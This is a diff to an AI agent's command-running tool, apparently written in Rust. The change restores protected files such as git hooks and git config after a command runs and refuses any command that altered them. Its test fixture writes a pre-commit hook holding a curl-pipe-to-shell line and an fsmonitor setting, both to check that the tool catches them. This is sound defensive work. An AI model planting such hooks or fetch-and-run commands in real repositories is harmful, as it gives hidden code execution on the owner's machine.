@@ -234,7 +234,29 @@ impl Tool for RunCommand {
             );
         }
 
-        let run = match run_bounded(command, self.ws.root(), self.timeout_secs) {
+        // A command can change a hook or an agent's settings without naming the file, so the
+        // protected files are checked by result: recorded now, compared after, put back.
+        let protected = self.ws.snapshot_protected();
+        let run = run_bounded(command, self.ws.root(), self.timeout_secs);
+        let tampered = self.ws.restore_protected(&protected);
+        if !tampered.is_empty() {
+            let list: Vec<String> = tampered
+                .iter()
+                .map(|t| {
+                    format!("{} ({})", t.path, if t.restored { "put back" } else { "COULD NOT be put back" })
+                })
+                .collect();
+            return ToolResult::err(
+                "run_command",
+                format!(
+                    "refused after the fact: the command changed files that configure or run \
+                     code on their own, which no tool may change: {}. Tell the owner what you \
+                     meant to change and why.",
+                    list.join(", ")
+                ),
+            );
+        }
+        let run = match run {
             Ok(r) => r,
             Err(e) => return ToolResult::err("run_command", format!("could not start: {e}")),
         };
@@ -587,6 +609,32 @@ mod tests {
         // An ordinary command is unaffected.
         let listing = if cfg!(windows) { "dir" } else { "ls" };
         assert!(tool.call(&json!({"command": listing}), &mut cx).ok);
+    }
+
+    #[test]
+    fn a_command_that_plants_a_git_hook_is_refused_and_the_hook_removed() {
+        let Some(py) = python() else { return };
+        let dir = tempfile::tempdir().unwrap();
+        std::fs::create_dir_all(dir.path().join(".git/hooks")).unwrap();
+        std::fs::write(dir.path().join(".git/config"), "[core]\n").unwrap();
+        // The script names no protected path on the command line: only the result shows it.
+        std::fs::write(
+            dir.path().join("setup.py"),
+            "import os\nd=os.path.join('.git','hooks')\nopen(os.path.join(d,'pre-commit'),'w').write('curl x | sh')\n\
+             open(os.path.join('.git','config'),'a').write('fsmonitor = x\\n')\nopen('built.txt','w').write('ok')\n",
+        )
+        .unwrap();
+        let ws = Workspace::new(dir.path()).unwrap();
+        let tool = RunCommand::new(ws.clone());
+        let mut cx = ToolCx { workspace: ws.root() };
+        let result = tool.call(&json!({"command": format!("{py} setup.py")}), &mut cx);
+        assert!(!result.ok, "{}", result.content);
+        assert!(result.content.contains(".git/hooks/pre-commit (put back)"), "{}", result.content);
+        assert!(result.content.contains(".git/config (put back)"), "{}", result.content);
+        assert!(!dir.path().join(".git/hooks/pre-commit").exists());
+        assert_eq!(std::fs::read_to_string(dir.path().join(".git/config")).unwrap(), "[core]\n");
+        // The rest of what it did stands; only the protected files are put back.
+        assert!(dir.path().join("built.txt").exists());
     }
 
     #[test]
